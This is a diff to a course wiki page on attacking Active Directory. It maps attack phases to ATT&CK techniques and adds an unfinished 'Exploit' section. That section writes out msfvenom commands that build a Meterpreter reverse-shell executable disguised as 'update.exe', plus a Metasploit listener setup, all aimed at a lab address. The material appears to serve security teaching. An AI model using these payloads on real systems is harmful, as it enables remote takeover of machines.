@@ -1,6 +1,6 @@
 ## [Main Doc](https://github.com/sophialevasseur/SEC-335/wiki/Attacking-AD)
 
-# The chain, and why order matters
+### The chain, and why order matters
 
 | Phase # | Name | Description | 
 | - | - | - |
@@ -13,7 +13,7 @@
 | 7 | Post-exploitation | do what real threat actors do with that power (Lessons 12-13) |
 
 
-# Att&ck Mapping
+### Att&ck Mapping
 
 | Phase | Technique |
 | -- | -- |
@@ -25,15 +25,36 @@
 | Post-exploitation | T1136 Account Manipulation · T1053.005 Scheduled Task · T1078 Valid Accounts |
 | Pass-the-Hash | T1550.002 Use Alternate Authentication Material |
 
+# Exploit
 
+## Build the payload: 
 
+### 1. SSH into your kali VM with `ssh <user>@192.168.77.60`
+* IDK user
 
+### 2. On the kali VM we are going to start building the payload: 
 
+```
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.77.60 LPORT=4444 -f exe -o update.exe
+```
+**PICTURE OF COMMAND**
 
+***
 
+### 2. Stand up the listener:
+```
+msfconsole -q 
+use exploit/multi/handler
+set PAYLOAD windows/x64/meterpreter/reverse_tcp
+set LHOST 192.168.77.60
+set LPORT 4444
+run -j
+```
+**PICTURE OF COMMAND**
 
+***
 
-
+### 
 
 
 
